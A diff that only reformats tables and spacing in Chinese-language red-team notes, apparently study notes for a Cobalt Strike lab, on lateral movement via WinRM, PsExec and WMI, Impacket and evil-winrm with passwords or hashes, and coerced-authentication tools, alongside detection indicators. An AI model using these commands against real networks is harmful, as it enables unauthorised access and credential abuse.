@@ -9,7 +9,7 @@
 ### Cobalt Strike 三种策略
 
 | 策略 | 命令 | 说明 |
-| ------|------|------|
+| ------ | ------ | ------ |
 | **jump** | `jump [method] [target] [listener]` | 一键生成 Beacon 并连接 |
 | **remote-exec** | `remote-exec [method] [target] [command]` | 远程执行命令，手动管理 Payload |
 | **自定义** | cd + upload + run 等 | 完全自定义，最大控制 |
@@ -17,7 +17,7 @@
 ### 横向移动方法
 
 | 方法 | 进程 | 权限 | 检测点 |
-| ------|------|------|--------|
+| ------ | ------ | ------ | -------- |
 | **WinRM** | wsmprovhost.exe | 调用用户 (高完整性) | WinRM 合法使用，误报多 |
 | **PsExec** | 自定义服务 | SYSTEM | Event 4697 服务创建 |
 | **WMI** | WmiPrvSE.exe | 调用用户 | WmiPrvSE 子进程 |
@@ -37,6 +37,7 @@ beacon> jump winrm64 web.dev.cyberbotic.io smb
 - 进程是 "WinRM 插件的主机进程"，合法使用也会出现
 
 **通过 WinRM 手动连接**:
+
 ```
 evil-winrm -i <target_ip> -u <user> -p <pass>
 evil-winrm -i <target_ip> -u <user> -H <hash>
@@ -60,6 +61,7 @@ beacon> jump psexec64 fs.dev.cyberbotic.io smb
 - PsExec_psh: 使用 PowerShell 单行，不复制二进制
 
 **通过 Impacket PsExec**:
+
 ```
 # 密码
 impacket-psexec <user>:<pass>@<target_ip>
@@ -86,6 +88,7 @@ beacon> remote-exec wmi web.dev.cyberbotic.io C:\Windows\beacon.exe
 - **CoInitializeSecurity 问题**: 每个进程只能调用一次，可能影响后续 BOF 的模拟身份
 
 **通过 Impacket WMI**:
+
 ```
 impacket-wmiexec <user>:<pass>@<target_ip>
 impacket-wmiexec -hashes :<hash> <user>@<target_ip>
@@ -302,7 +305,7 @@ python3 ticketConverter.py bfarmer.kirbi bfarmer.ccache
 ### 强制认证技术
 
 | 技术 | 工具 |
-| ------|------|
+| ------ | ------ |
 | 打印机 Spooler | SpoolSample |
 | MS-EFS | PetitPotam |
 | 通用触发 | SharpSystemTriggers |
